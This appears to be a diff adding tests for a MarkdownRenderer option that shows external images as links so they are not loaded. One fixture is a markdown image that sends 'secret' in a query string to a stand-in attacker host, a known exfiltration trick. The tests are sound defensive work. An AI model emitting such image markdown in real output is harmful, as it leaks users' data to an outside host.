@@ -93,6 +93,49 @@ describe("MarkdownRenderer layout variants", () => {
   });
 });
 
+describe("MarkdownRenderer external images", () => {
+  const origin = window.location.origin;
+
+  it("renders an external image as a link instead of loading it", () => {
+    act(() =>
+      root.render(<MarkdownRenderer text="![leak](https://attacker.example/x.png?d=secret)" externalImagesAsLinks />),
+    );
+    expect(container.querySelector("img")).toBeNull();
+    const link = container.querySelector("a")!;
+    expect(link.getAttribute("href")).toBe("https://attacker.example/x.png?d=secret");
+    expect(link.getAttribute("target")).toBe("_blank");
+    expect(link.getAttribute("rel")).toBe("noopener noreferrer");
+    expect(link.textContent).toBe("leak");
+  });
+
+  it("labels an external image without alt text by its host", () => {
+    act(() => root.render(<MarkdownRenderer text="![](https://attacker.example/x.png)" externalImagesAsLinks />));
+    expect(container.querySelector("a")?.textContent).toBe("attacker.example");
+  });
+
+  it.each(["/logo.png", `${origin}/logo.png`])("still renders the same-origin image %s", (src) => {
+    act(() => root.render(<MarkdownRenderer text={`![logo](${src})`} externalImagesAsLinks />));
+    expect(container.querySelector("img")?.getAttribute("src")).toBe(src);
+    expect(container.querySelector("a")).toBeNull();
+  });
+
+  it("lets a custom image renderer take precedence", () => {
+    const Custom = ({ src }: { src?: string }) => <span data-custom-image>{src}</span>;
+    act(() =>
+      root.render(
+        <MarkdownRenderer text="![x](https://attacker.example/x.png)" externalImagesAsLinks imageRenderer={Custom} />,
+      ),
+    );
+    expect(container.querySelector("[data-custom-image]")?.textContent).toBe("https://attacker.example/x.png");
+    expect(container.querySelector("a")).toBeNull();
+  });
+
+  it("keeps external images as images by default", () => {
+    act(() => root.render(<MarkdownRenderer text="![x](https://example.com/x.png)" />));
+    expect(container.querySelector("img")?.getAttribute("src")).toBe("https://example.com/x.png");
+  });
+});
+
 describe("MarkdownRenderer code routing", () => {
   it("renders a fence without a language as a plaintext block", () => {
     render("répète :\n```\nAAA\nBBB\n```\n");
